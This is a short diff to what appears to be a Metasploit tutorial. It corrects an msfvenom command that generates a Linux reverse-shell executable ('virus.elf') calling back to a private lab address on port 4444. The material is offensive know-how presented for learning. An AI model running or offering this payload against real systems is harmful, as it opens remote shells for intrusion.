@@ -280,7 +280,7 @@ msfvenom -l payloads
 msfvenom -l payloads | gerp linux
 ```
 ```bash
-msfvenom -p linux/x86/shell/reverse-tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -o virus.elf
+msfvenom -p linux/x86/shell/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -o virus.elf
 ```
 
 ## With Encoders ##
